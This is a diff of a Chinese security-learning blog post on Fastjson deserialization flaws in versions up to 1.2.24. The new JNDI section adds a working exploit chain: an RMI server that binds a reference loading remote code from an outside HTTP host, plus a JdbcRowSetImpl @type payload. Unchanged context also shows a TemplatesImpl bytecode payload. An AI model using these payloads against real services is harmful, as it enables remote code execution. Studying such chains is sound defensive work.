@@ -8,7 +8,7 @@
     <meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=1" />
     <meta name="description" content="fastjson基础用法Fastjson是Alibaba开发的Java语言编写的高性能JSON库，用于将数据在JSON和Java Object之间互相转换，提供两个主要接口JSON.toJSONString和JSON.parseObject&#x2F;JSON.parse来分别实现序列化和反序列化操作。 123456&lt;dependency&gt;    &lt;groupId&gt;com.">
 <meta property="og:type" content="article">
-<meta property="og:title" content="FastJson专区">
+<meta property="og:title" content="FastJson专区（不同版本利用...）">
 <meta property="og:url" content="https://q1ng-li.github.io/2026/10/17/blog58/index.html">
 <meta property="og:site_name" content="q1ng">
 <meta property="og:description" content="fastjson基础用法Fastjson是Alibaba开发的Java语言编写的高性能JSON库，用于将数据在JSON和Java Object之间互相转换，提供两个主要接口JSON.toJSONString和JSON.parseObject&#x2F;JSON.parse来分别实现序列化和反序列化操作。 123456&lt;dependency&gt;    &lt;groupId&gt;com.">
@@ -61,8 +61,17 @@
 <meta property="og:image" content="https://q1ng-li.github.io/images/image-20261029103209102.png">
 <meta property="og:image" content="https://q1ng-li.github.io/images/image-20261029103510067.png">
 <meta property="og:image" content="https://q1ng-li.github.io/images/image-20261029103712931.png">
+<meta property="og:image" content="https://q1ng-li.github.io/images/image-20261112191400320.png">
+<meta property="og:image" content="https://q1ng-li.github.io/images/image-20261112191559091.png">
+<meta property="og:image" content="https://q1ng-li.github.io/images/image-20261112200313393.png">
+<meta property="og:image" content="https://q1ng-li.github.io/images/image-20261112200751197.png">
+<meta property="og:image" content="https://q1ng-li.github.io/images/image-20261112201628919.png">
+<meta property="og:image" content="https://q1ng-li.github.io/images/image-20261112201410006.png">
+<meta property="og:image" content="https://q1ng-li.github.io/images/image-20261112201852089.png">
+<meta property="og:image" content="https://q1ng-li.github.io/images/image-20261112202237785.png">
+<meta property="og:image" content="https://q1ng-li.github.io/images/image-20261112202742389.png">
 <meta property="article:published_time" content="2026-10-17T10:04:40.000Z">
-<meta property="article:modified_time" content="2026-10-29T03:41:36.034Z">
+<meta property="article:modified_time" content="2026-11-12T12:36:15.059Z">
 <meta property="article:author" content="q1ng">
 <meta property="article:tag" content="java安全">
 <meta name="twitter:card" content="summary">
@@ -86,7 +95,7 @@
         
     
     <!-- title -->
-    <title>FastJson专区</title>
+    <title>FastJson专区（不同版本利用...）</title>
     <!-- styles -->
     
 <link rel="stylesheet" href="/lib/font-awesome/css/font-awesome.min.css">
@@ -164,10 +173,10 @@
     <span id="actions">
       <ul>
         
-        <li><a class="icon" href="/2026/10/21/blog59/"><i class="fa fa-chevron-left" aria-hidden="true" onmouseover='$("#i-prev").toggle();' onmouseout='$("#i-prev").toggle();'></i></a></li>
+        <li><a class="icon" href="/2026/10/17/blog57/"><i class="fa fa-chevron-left" aria-hidden="true" onmouseover='$("#i-prev").toggle();' onmouseout='$("#i-prev").toggle();'></i></a></li>
         
         
-        <li><a class="icon" href="/2026/10/17/blog56/"><i class="fa fa-chevron-right" aria-hidden="true" onmouseover='$("#i-next").toggle();' onmouseout='$("#i-next").toggle();'></i></a></li>
+        <li><a class="icon" href="/2026/10/15/blog55/"><i class="fa fa-chevron-right" aria-hidden="true" onmouseover='$("#i-next").toggle();' onmouseout='$("#i-next").toggle();'></i></a></li>
         
         <li><a class="icon" href="#" onclick="$('html, body').animate({ scrollTop: 0 }, 'fast');"><i class="fa fa-chevron-up" aria-hidden="true" onmouseover='$("#i-top").toggle();' onmouseout='$("#i-top").toggle();'></i></a></li>
         <li><a class="icon" href="#"><i class="fa fa-share-alt" aria-hidden="true" onmouseover='$("#i-share").toggle();' onmouseout='$("#i-share").toggle();' onclick='$("#share").toggle();return false;'></i></a></li>
@@ -181,20 +190,20 @@
     <div id="share" style="display: none">
       <ul>
   <li><a class="icon" target="_blank" rel="noopener" href="http://www.facebook.com/sharer.php?u=https://q1ng-li.github.io/2026/10/17/blog58/"><i class="fa fa-facebook " aria-hidden="true"></i></a></li>
-  <li><a class="icon" target="_blank" rel="noopener" href="https://twitter.com/share?url=https://q1ng-li.github.io/2026/10/17/blog58/&text=FastJson专区"><i class="fa fa-twitter " aria-hidden="true"></i></a></li>
-  <li><a class="icon" target="_blank" rel="noopener" href="http://www.linkedin.com/shareArticle?url=https://q1ng-li.github.io/2026/10/17/blog58/&title=FastJson专区"><i class="fa fa-linkedin " aria-hidden="true"></i></a></li>
-  <li><a class="icon" target="_blank" rel="noopener" href="https://pinterest.com/pin/create/bookmarklet/?url=https://q1ng-li.github.io/2026/10/17/blog58/&is_video=false&description=FastJson专区"><i class="fa fa-pinterest " aria-hidden="true"></i></a></li>
-  <li><a class="icon" href="mailto:?subject=FastJson专区&body=Check out this article: https://q1ng-li.github.io/2026/10/17/blog58/"><i class="fa fa-envelope " aria-hidden="true"></i></a></li>
-  <li><a class="icon" target="_blank" rel="noopener" href="https://getpocket.com/save?url=https://q1ng-li.github.io/2026/10/17/blog58/&title=FastJson专区"><i class="fa fa-get-pocket " aria-hidden="true"></i></a></li>
-  <li><a class="icon" target="_blank" rel="noopener" href="http://reddit.com/submit?url=https://q1ng-li.github.io/2026/10/17/blog58/&title=FastJson专区"><i class="fa fa-reddit " aria-hidden="true"></i></a></li>
-  <li><a class="icon" target="_blank" rel="noopener" href="http://www.stumbleupon.com/submit?url=https://q1ng-li.github.io/2026/10/17/blog58/&title=FastJson专区"><i class="fa fa-stumbleupon " aria-hidden="true"></i></a></li>
-  <li><a class="icon" target="_blank" rel="noopener" href="http://digg.com/submit?url=https://q1ng-li.github.io/2026/10/17/blog58/&title=FastJson专区"><i class="fa fa-digg " aria-hidden="true"></i></a></li>
-  <li><a class="icon" target="_blank" rel="noopener" href="http://www.tumblr.com/share/link?url=https://q1ng-li.github.io/2026/10/17/blog58/&name=FastJson专区&description="><i class="fa fa-tumblr " aria-hidden="true"></i></a></li>
+  <li><a class="icon" target="_blank" rel="noopener" href="https://twitter.com/share?url=https://q1ng-li.github.io/2026/10/17/blog58/&text=FastJson专区（不同版本利用...）"><i class="fa fa-twitter " aria-hidden="true"></i></a></li>
+  <li><a class="icon" target="_blank" rel="noopener" href="http://www.linkedin.com/shareArticle?url=https://q1ng-li.github.io/2026/10/17/blog58/&title=FastJson专区（不同版本利用...）"><i class="fa fa-linkedin " aria-hidden="true"></i></a></li>
+  <li><a class="icon" target="_blank" rel="noopener" href="https://pinterest.com/pin/create/bookmarklet/?url=https://q1ng-li.github.io/2026/10/17/blog58/&is_video=false&description=FastJson专区（不同版本利用...）"><i class="fa fa-pinterest " aria-hidden="true"></i></a></li>
+  <li><a class="icon" href="mailto:?subject=FastJson专区（不同版本利用...）&body=Check out this article: https://q1ng-li.github.io/2026/10/17/blog58/"><i class="fa fa-envelope " aria-hidden="true"></i></a></li>
+  <li><a class="icon" target="_blank" rel="noopener" href="https://getpocket.com/save?url=https://q1ng-li.github.io/2026/10/17/blog58/&title=FastJson专区（不同版本利用...）"><i class="fa fa-get-pocket " aria-hidden="true"></i></a></li>
+  <li><a class="icon" target="_blank" rel="noopener" href="http://reddit.com/submit?url=https://q1ng-li.github.io/2026/10/17/blog58/&title=FastJson专区（不同版本利用...）"><i class="fa fa-reddit " aria-hidden="true"></i></a></li>
+  <li><a class="icon" target="_blank" rel="noopener" href="http://www.stumbleupon.com/submit?url=https://q1ng-li.github.io/2026/10/17/blog58/&title=FastJson专区（不同版本利用...）"><i class="fa fa-stumbleupon " aria-hidden="true"></i></a></li>
+  <li><a class="icon" target="_blank" rel="noopener" href="http://digg.com/submit?url=https://q1ng-li.github.io/2026/10/17/blog58/&title=FastJson专区（不同版本利用...）"><i class="fa fa-digg " aria-hidden="true"></i></a></li>
+  <li><a class="icon" target="_blank" rel="noopener" href="http://www.tumblr.com/share/link?url=https://q1ng-li.github.io/2026/10/17/blog58/&name=FastJson专区（不同版本利用...）&description="><i class="fa fa-tumblr " aria-hidden="true"></i></a></li>
 </ul>
 
     </div>
     <div id="toc">
-      <ol class="toc"><li class="toc-item toc-level-1"><a class="toc-link" href="#fastjson%E5%9F%BA%E7%A1%80%E7%94%A8%E6%B3%95"><span class="toc-number">1.</span> <span class="toc-text">fastjson基础用法</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#%E6%B3%A8%E8%A7%A3-type"><span class="toc-number">1.0.1.</span> <span class="toc-text">注解@type</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#%E5%8F%8D%E5%BA%8F%E5%88%97%E5%8C%96%E6%B5%81%E7%A8%8B"><span class="toc-number">1.0.2.</span> <span class="toc-text">反序列化流程</span></a></li></ol></li></ol></li><li class="toc-item toc-level-1"><a class="toc-link" href="#fastjson-%E6%BC%8F%E6%B4%9E%E5%A7%BF%E5%8A%BF"><span class="toc-number">2.</span> <span class="toc-text">fastjson 漏洞姿势</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#fastjson"><span class="toc-number">2.0.1.</span> <span class="toc-text">fastjson&lt;&#x3D;1.2.24</span></a><ol class="toc-child"><li class="toc-item toc-level-4"><a class="toc-link" href="#Templatelmpl-%E2%80%94%E2%80%94-%E4%B8%8D%E5%87%BA%E7%BD%91"><span class="toc-number">2.0.1.1.</span> <span class="toc-text">Templatelmpl  —— 不出网</span></a></li><li class="toc-item toc-level-4"><a class="toc-link" href="#JNDI%E5%88%A9%E7%94%A8%E9%93%BE"><span class="toc-number">2.0.1.2.</span> <span class="toc-text">JNDI利用链</span></a></li></ol></li></ol></li></ol></li><li class="toc-item toc-level-1"><a class="toc-link" href="#%E5%8F%82%E8%80%83"><span class="toc-number">3.</span> <span class="toc-text">参考</span></a></li></ol>
+      <ol class="toc"><li class="toc-item toc-level-1"><a class="toc-link" href="#fastjson%E5%9F%BA%E7%A1%80%E7%94%A8%E6%B3%95"><span class="toc-number">1.</span> <span class="toc-text">fastjson基础用法</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#%E6%B3%A8%E8%A7%A3-type"><span class="toc-number">1.0.1.</span> <span class="toc-text">注解@type</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#%E5%8F%8D%E5%BA%8F%E5%88%97%E5%8C%96%E6%B5%81%E7%A8%8B"><span class="toc-number">1.0.2.</span> <span class="toc-text">反序列化流程</span></a></li></ol></li></ol></li><li class="toc-item toc-level-1"><a class="toc-link" href="#fastjson-%E6%BC%8F%E6%B4%9E%E5%A7%BF%E5%8A%BF"><span class="toc-number">2.</span> <span class="toc-text">fastjson 漏洞姿势</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#fastjson"><span class="toc-number">2.0.1.</span> <span class="toc-text">fastjson&lt;&#x3D;1.2.24</span></a><ol class="toc-child"><li class="toc-item toc-level-4"><a class="toc-link" href="#Templateslmpl-%E2%80%94%E2%80%94-%E4%B8%8D%E5%87%BA%E7%BD%91"><span class="toc-number">2.0.1.1.</span> <span class="toc-text">Templateslmpl  —— 不出网</span></a></li><li class="toc-item toc-level-4"><a class="toc-link" href="#JNDI%E5%88%A9%E7%94%A8%E9%93%BE-%E2%80%93-%E5%87%BA%E7%BD%91"><span class="toc-number">2.0.1.2.</span> <span class="toc-text">JNDI利用链  – 出网</span></a></li></ol></li></ol></li></ol></li><li class="toc-item toc-level-1"><a class="toc-link" href="#%E5%8F%82%E8%80%83"><span class="toc-number">3.</span> <span class="toc-text">参考</span></a></li></ol>
     </div>
   </span>
 </div>
@@ -206,7 +215,7 @@
   <header>
     
     <h1 class="posttitle" itemprop="name headline">
-        FastJson专区
+        FastJson专区（不同版本利用...）
     </h1>
 
 
@@ -286,7 +295,7 @@
 <p><img src="/./../images/image-20261027195436573.png" alt="image-20261027195436573"></p>
 <p>最后调用JavaBeanDeserializer.deserialze实现反序列化</p>
 <p><img src="/./../images/image-20261027201110965.png" alt="image-20261027201110965"></p>
-<h1 id="fastjson-漏洞姿势"><a href="#fastjson-漏洞姿势" class="headerlink" title="fastjson 漏洞姿势"></a>fastjson 漏洞姿势</h1><h3 id="fastjson"><a href="#fastjson" class="headerlink" title="fastjson&lt;&#x3D;1.2.24"></a>fastjson&lt;&#x3D;1.2.24</h3><h4 id="Templatelmpl-——-不出网"><a href="#Templatelmpl-——-不出网" class="headerlink" title="Templatelmpl  —— 不出网"></a>Templatelmpl  —— 不出网</h4><p>这个利用链要求还是很高的，需要设置<code>Feature.SupportNonPublicField</code>才能成功触发</p>
+<h1 id="fastjson-漏洞姿势"><a href="#fastjson-漏洞姿势" class="headerlink" title="fastjson 漏洞姿势"></a>fastjson 漏洞姿势</h1><h3 id="fastjson"><a href="#fastjson" class="headerlink" title="fastjson&lt;&#x3D;1.2.24"></a>fastjson&lt;&#x3D;1.2.24</h3><h4 id="Templateslmpl-——-不出网"><a href="#Templateslmpl-——-不出网" class="headerlink" title="Templateslmpl  —— 不出网"></a>Templateslmpl  —— 不出网</h4><p>这个利用链要求还是很高的，需要设置<code>Feature.SupportNonPublicField</code>才能成功触发</p>
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br><span class="line">31</span><br><span class="line">32</span><br><span class="line">33</span><br><span class="line">34</span><br><span class="line">35</span><br><span class="line">36</span><br><span class="line">37</span><br><span class="line">38</span><br><span class="line">39</span><br><span class="line">40</span><br><span class="line">41</span><br><span class="line">42</span><br></pre></td><td class="code"><pre><code class="hljs plaintext">package fastjson_vuln;<br><br>import com.alibaba.fastjson.JSON;<br>import com.alibaba.fastjson.parser.Feature;<br>import com.alibaba.fastjson.parser.ParserConfig;<br><br>import java.io.ByteArrayOutputStream;<br>import java.io.IOException;<br>import java.io.InputStream;<br><br>public class fastjson_Tem &#123;<br>    public static byte[] gen_bytescode() throws ClassNotFoundException &#123;<br>        Class clazz = Class.forName(&quot;fastjson_vuln.HelloTemplatesImpl&quot;);<br>        String resource = clazz.getName().replace(&#x27;.&#x27;, &#x27;/&#x27;) + &quot;.class&quot;;<br>        try (InputStream in = clazz.getClassLoader().getResourceAsStream(resource);<br>             ByteArrayOutputStream out = new ByteArrayOutputStream()) &#123;<br>            if (in == null) &#123;<br>                throw new IllegalStateException(&quot;找不到类文件: &quot; + resource);<br>            &#125;<br>            byte[] buf = new byte[4096];<br>            int n;<br>            while ((n = in.read(buf)) != -1) &#123;<br>                out.write(buf, 0, n);<br>            &#125;<br>            return out.toByteArray();<br>        &#125; catch (IOException e) &#123;<br>            throw new RuntimeException(e);<br>        &#125;<br>    &#125;<br><br>    public static void main(String[] args) throws ClassNotFoundException, NoSuchFieldException, IllegalAccessException &#123;<br>        ParserConfig config =new ParserConfig();<br>        String payload =  &quot;&#123;\n&quot; +<br>                &quot;  \&quot;@type\&quot;:\&quot;com.sun.org.apache.xalan.internal.xsltc.trax.TemplatesImpl\&quot;,\n&quot; +<br>                &quot;  \&quot;_bytecodes\&quot;:[\&quot;&quot; + gen_bytescode() + &quot;\&quot;],\n&quot; +<br>                &quot;  \&quot;_name\&quot;:\&quot;HelloTemplatesImpl\&quot;,\n&quot; +<br>                &quot;  \&quot;_tfactory\&quot;:&#123; \&quot;@type\&quot;:\&quot;com.sun.org.apache.xalan.internal.xsltc.trax.TransformerFactoryImpl\&quot; &#125;,\n&quot; +<br>                &quot;  \&quot;_outputProperties\&quot;:&#123;&#125;\n&quot; +<br>                &quot;&#125;&quot;;<br>        Object obj = JSON.parseObject(payload, Object.class, config, Feature.SupportNonPublicField);<br>    &#125;<br>&#125;<br></code></pre></td></tr></table></figure>
 
 <p>关于大部分TemplatesImpl都在cc链中提到过，这里我们可以下个断点，跟进看看程序内部的操作</p>
@@ -387,7 +396,44 @@
 <p>接着跟进bytesValue,这里对text也就是_bytecodes的内容进行base64解码</p>
 <p><img src="/./../images/image-20261029103712931.png" alt="image-20261029103712931"></p>
 <p>如果没有进行base64编码，在这里解码后就会出错，后续也就无法成功调用。</p>
-<h4 id="JNDI利用链"><a href="#JNDI利用链" class="headerlink" title="JNDI利用链"></a>JNDI利用链</h4><h1 id="参考"><a href="#参考" class="headerlink" title="参考"></a>参考</h1><p><a target="_blank" rel="noopener" href="https://yuy0ung.github.io/blog/java%E5%AE%89%E5%85%A8/%E7%BB%8F%E5%85%B8%E6%BC%8F%E6%B4%9E/fastjson%E5%8F%8D%E5%BA%8F%E5%88%97%E5%8C%96%E6%BC%8F%E6%B4%9E/">Fastjson反序列化漏洞 | Yuy0ung的知识库</a></p>
+<h4 id="JNDI利用链-–-出网"><a href="#JNDI利用链-–-出网" class="headerlink" title="JNDI利用链  – 出网"></a>JNDI利用链  – 出网</h4><p>在此之前，先介绍以下JNDI，转见《JNDI原理分析学习》</p>
+<p>这里是基于<strong>JdbcRowSetImpl</strong>的利用链</p>
+<p>首先启动jndi_rmi的服务</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br></pre></td><td class="code"><pre><code class="hljs plaintext">package fastjson_vuln;<br><br>import javax.naming.InitialContext;<br>import javax.naming.NamingException;<br>import javax.naming.Reference;<br>import java.rmi.RemoteException;<br>import java.rmi.registry.LocateRegistry;<br><br><br>    public class jndiRmiServer &#123;<br>        public static void main(String[] args) throws NamingException, RemoteException &#123;<br><br>            LocateRegistry.createRegistry(1099);<br><br>            InitialContext initialContext = new InitialContext();<br>//        initialContext.rebind(&quot;rmi://127.0.0.1:1099/jndi_rmi&quot;, new rmiObjectImpl());<br>            Reference refObj = new Reference(&quot;EvilRef&quot;, &quot;EvilRef&quot;, &quot;http://103.218.242.206:7777/&quot;);<br>            initialContext.rebind(&quot;rmi://127.0.0.1:1099/evilObj&quot;,refObj);<br><br>        &#125;<br>    &#125;<br></code></pre></td></tr></table></figure>
+
+<p>payload很简单</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br></pre></td><td class="code"><pre><code class="hljs plaintext">package fastjson_vuln;<br><br>import com.alibaba.fastjson.JSON;<br><br>public class fastjsonJndi &#123;<br>    public static void main(String[] args) throws Exception &#123;<br>        String payload=&quot;&#123;\&quot;@type\&quot;:\&quot;com.sun.rowset.JdbcRowSetImpl\&quot;, \&quot;dataSourceName\&quot;:\&quot;rmi://127.0.0.1:1099/evilObj\&quot;, \&quot;autoCommit\&quot;:true&#125;&quot;;<br>        JSON.parse(payload);<br>    &#125;<br>&#125;<br></code></pre></td></tr></table></figure>
+
+<blockquote>
+<p><em>接下来就分析一下JdbcRowSetImpl自身</em></p>
+</blockquote>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br></pre></td><td class="code"><pre><code class="hljs plaintext">package fastjson_vuln;<br><br>import com.sun.rowset.JdbcRowSetImpl;<br><br>import java.sql.SQLException;<br><br>public class jdbcRowPayload &#123;<br>    public static void main(String[] args) throws SQLException &#123;<br>        JdbcRowSetImpl jr=new JdbcRowSetImpl();<br>        jr.setDataSourceName(&quot;rmi://127.0.0.1:1099/evilObj&quot;);<br>        System.out.println(jr.getDataSourceName());<br>        jr.setAutoCommit(true);<br>    &#125;<br>&#125;<br></code></pre></td></tr></table></figure>
+
+<p>触发点在<code>setAutoCommit</code>方法</p>
+<p><img src="/./../images/image-20261112191400320.png" alt="image-20261112191400320"></p>
+<p>这里的conn用来获取对象连接，默认值为null;接下来会调用connect()方法，我们跟进看看</p>
+<p><img src="/./../images/image-20261112191559091.png" alt="image-20261112191559091"></p>
+<p>这里的InitialContext很熟悉，用lookup查询远程jndi服务，如果这里的<code>DataSourceName</code>变量可控，即可实现反序列化</p>
+<blockquote>
+<p><em>结合fastjson我们再分析一下</em></p>
+</blockquote>
+<p>这里我们直接从<code>DataSourceName</code>字段开始</p>
+<p><img src="/./../images/image-20261112200313393.png" alt="image-20261112200313393"></p>
+<p>这里是把sortedFieldDeserializers内容存在fieldInfo,跟进parseField</p>
+<p><img src="/./../images/image-20261112200751197.png" alt="image-20261112200751197"></p>
+<p>接着按照key,跟进parseFileld；说明上文的 boolean match &#x3D;&#x3D; true</p>
+<p><img src="/./../images/image-20261112201628919.png" alt="image-20261112201628919"></p>
+<p>进入后，跟进setValue</p>
+<p><img src="/./../images/image-20261112201410006.png" alt="image-20261112201410006"></p>
+<p>可以看到这里method&#x3D;setDataSourceName</p>
+<p><img src="/./../images/image-20261112201852089.png" alt="image-20261112201852089"></p>
+<p>最后调用method.invoke成功调用，实现赋值</p>
+<p>同样的步骤，给autoCommit赋值（即触发点）</p>
+<p><img src="/./../images/image-20261112202237785.png" alt="image-20261112202237785"></p>
+<p>这里解释了为什么写AutoCommit的原因，set前缀会自动添加</p>
+<p><img src="/./../images/image-20261112202742389.png" alt="image-20261112202742389"></p>
+<p>最后成功弹calc</p>
+<h1 id="参考"><a href="#参考" class="headerlink" title="参考"></a>参考</h1><p><a target="_blank" rel="noopener" href="https://yuy0ung.github.io/blog/java%E5%AE%89%E5%85%A8/%E7%BB%8F%E5%85%B8%E6%BC%8F%E6%B4%9E/fastjson%E5%8F%8D%E5%BA%8F%E5%88%97%E5%8C%96%E6%BC%8F%E6%B4%9E/">Fastjson反序列化漏洞 | Yuy0ung的知识库</a></p>
 <p><a target="_blank" rel="noopener" href="https://github.com/Y4tacker/JavaSec/blob/main/3.FastJson%E4%B8%93%E5%8C%BA/Fastjson%E5%9F%BA%E6%9C%AC%E7%94%A8%E6%B3%95/Fastjson%E5%9F%BA%E6%9C%AC%E7%94%A8%E6%B3%95.md">https://github.com/Y4tacker/JavaSec/blob/main/3.FastJson%E4%B8%93%E5%8C%BA/Fastjson%E5%9F%BA%E6%9C%AC%E7%94%A8%E6%B3%95/Fastjson%E5%9F%BA%E6%9C%AC%E7%94%A8%E6%B3%95.md</a></p>
 <p><a target="_blank" rel="noopener" href="https://okaytc.github.io/posts/ad3be047">java安全-fastjson及其TemplatesImpl链学习与分析 | Okaytc</a></p>
 <p><a target="_blank" rel="noopener" href="https://y4er.com/posts/fastjson-learn/">https://y4er.com/posts/fastjson-learn/</a></p>
@@ -419,21 +465,21 @@
     </div>
 
     <div id="toc-footer" style="display: none">
-      <ol class="toc"><li class="toc-item toc-level-1"><a class="toc-link" href="#fastjson%E5%9F%BA%E7%A1%80%E7%94%A8%E6%B3%95"><span class="toc-number">1.</span> <span class="toc-text">fastjson基础用法</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#%E6%B3%A8%E8%A7%A3-type"><span class="toc-number">1.0.1.</span> <span class="toc-text">注解@type</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#%E5%8F%8D%E5%BA%8F%E5%88%97%E5%8C%96%E6%B5%81%E7%A8%8B"><span class="toc-number">1.0.2.</span> <span class="toc-text">反序列化流程</span></a></li></ol></li></ol></li><li class="toc-item toc-level-1"><a class="toc-link" href="#fastjson-%E6%BC%8F%E6%B4%9E%E5%A7%BF%E5%8A%BF"><span class="toc-number">2.</span> <span class="toc-text">fastjson 漏洞姿势</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#fastjson"><span class="toc-number">2.0.1.</span> <span class="toc-text">fastjson&lt;&#x3D;1.2.24</span></a><ol class="toc-child"><li class="toc-item toc-level-4"><a class="toc-link" href="#Templatelmpl-%E2%80%94%E2%80%94-%E4%B8%8D%E5%87%BA%E7%BD%91"><span class="toc-number">2.0.1.1.</span> <span class="toc-text">Templatelmpl  —— 不出网</span></a></li><li class="toc-item toc-level-4"><a class="toc-link" href="#JNDI%E5%88%A9%E7%94%A8%E9%93%BE"><span class="toc-number">2.0.1.2.</span> <span class="toc-text">JNDI利用链</span></a></li></ol></li></ol></li></ol></li><li class="toc-item toc-level-1"><a class="toc-link" href="#%E5%8F%82%E8%80%83"><span class="toc-number">3.</span> <span class="toc-text">参考</span></a></li></ol>
+      <ol class="toc"><li class="toc-item toc-level-1"><a class="toc-link" href="#fastjson%E5%9F%BA%E7%A1%80%E7%94%A8%E6%B3%95"><span class="toc-number">1.</span> <span class="toc-text">fastjson基础用法</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#%E6%B3%A8%E8%A7%A3-type"><span class="toc-number">1.0.1.</span> <span class="toc-text">注解@type</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#%E5%8F%8D%E5%BA%8F%E5%88%97%E5%8C%96%E6%B5%81%E7%A8%8B"><span class="toc-number">1.0.2.</span> <span class="toc-text">反序列化流程</span></a></li></ol></li></ol></li><li class="toc-item toc-level-1"><a class="toc-link" href="#fastjson-%E6%BC%8F%E6%B4%9E%E5%A7%BF%E5%8A%BF"><span class="toc-number">2.</span> <span class="toc-text">fastjson 漏洞姿势</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#fastjson"><span class="toc-number">2.0.1.</span> <span class="toc-text">fastjson&lt;&#x3D;1.2.24</span></a><ol class="toc-child"><li class="toc-item toc-level-4"><a class="toc-link" href="#Templateslmpl-%E2%80%94%E2%80%94-%E4%B8%8D%E5%87%BA%E7%BD%91"><span class="toc-number">2.0.1.1.</span> <span class="toc-text">Templateslmpl  —— 不出网</span></a></li><li class="toc-item toc-level-4"><a class="toc-link" href="#JNDI%E5%88%A9%E7%94%A8%E9%93%BE-%E2%80%93-%E5%87%BA%E7%BD%91"><span class="toc-number">2.0.1.2.</span> <span class="toc-text">JNDI利用链  – 出网</span></a></li></ol></li></ol></li></ol></li><li class="toc-item toc-level-1"><a class="toc-link" href="#%E5%8F%82%E8%80%83"><span class="toc-number">3.</span> <span class="toc-text">参考</span></a></li></ol>
     </div>
 
     <div id="share-footer" style="display: none">
       <ul>
   <li><a class="icon" target="_blank" rel="noopener" href="http://www.facebook.com/sharer.php?u=https://q1ng-li.github.io/2026/10/17/blog58/"><i class="fa fa-facebook fa-lg" aria-hidden="true"></i></a></li>
-  <li><a class="icon" target="_blank" rel="noopener" href="https://twitter.com/share?url=https://q1ng-li.github.io/2026/10/17/blog58/&text=FastJson专区"><i class="fa fa-twitter fa-lg" aria-hidden="true"></i></a></li>
-  <li><a class="icon" target="_blank" rel="noopener" href="http://www.linkedin.com/shareArticle?url=https://q1ng-li.github.io/2026/10/17/blog58/&title=FastJson专区"><i class="fa fa-linkedin fa-lg" aria-hidden="true"></i></a></li>
-  <li><a class="icon" target="_blank" rel="noopener" href="https://pinterest.com/pin/create/bookmarklet/?url=https://q1ng-li.github.io/2026/10/17/blog58/&is_video=false&description=FastJson专区"><i class="fa fa-pinterest fa-lg" aria-hidden="true"></i></a></li>
-  <li><a class="icon" href="mailto:?subject=FastJson专区&body=Check out this article: https://q1ng-li.github.io/2026/10/17/blog58/"><i class="fa fa-envelope fa-lg" aria-hidden="true"></i></a></li>
-  <li><a class="icon" target="_blank" rel="noopener" href="https://getpocket.com/save?url=https://q1ng-li.github.io/2026/10/17/blog58/&title=FastJson专区"><i class="fa fa-get-pocket fa-lg" aria-hidden="true"></i></a></li>
-  <li><a class="icon" target="_blank" rel="noopener" href="http://reddit.com/submit?url=https://q1ng-li.github.io/2026/10/17/blog58/&title=FastJson专区"><i class="fa fa-reddit fa-lg" aria-hidden="true"></i></a></li>
-  <li><a class="icon" target="_blank" rel="noopener" href="http://www.stumbleupon.com/submit?url=https://q1ng-li.github.io/2026/10/17/blog58/&title=FastJson专区"><i class="fa fa-stumbleupon fa-lg" aria-hidden="true"></i></a></li>
-  <li><a class="icon" target="_blank" rel="noopener" href="http://digg.com/submit?url=https://q1ng-li.github.io/2026/10/17/blog58/&title=FastJson专区"><i class="fa fa-digg fa-lg" aria-hidden="true"></i></a></li>
-  <li><a class="icon" target="_blank" rel="noopener" href="http://www.tumblr.com/share/link?url=https://q1ng-li.github.io/2026/10/17/blog58/&name=FastJson专区&description="><i class="fa fa-tumblr fa-lg" aria-hidden="true"></i></a></li>
+  <li><a class="icon" target="_blank" rel="noopener" href="https://twitter.com/share?url=https://q1ng-li.github.io/2026/10/17/blog58/&text=FastJson专区（不同版本利用...）"><i class="fa fa-twitter fa-lg" aria-hidden="true"></i></a></li>
